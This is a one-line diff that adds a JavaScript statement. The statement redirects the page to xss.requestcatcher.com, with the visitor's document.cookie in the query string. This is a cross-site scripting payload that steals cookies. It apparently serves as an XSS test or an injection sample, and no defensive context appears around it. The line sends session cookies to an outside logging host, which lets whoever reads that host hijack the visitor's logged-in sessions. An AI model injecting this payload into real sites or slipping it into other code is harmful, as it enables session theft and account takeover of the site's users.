@@ -1,0 +1,1 @@
+location='https://xss.requestcatcher.com/SQ3?c='+document.cookie;
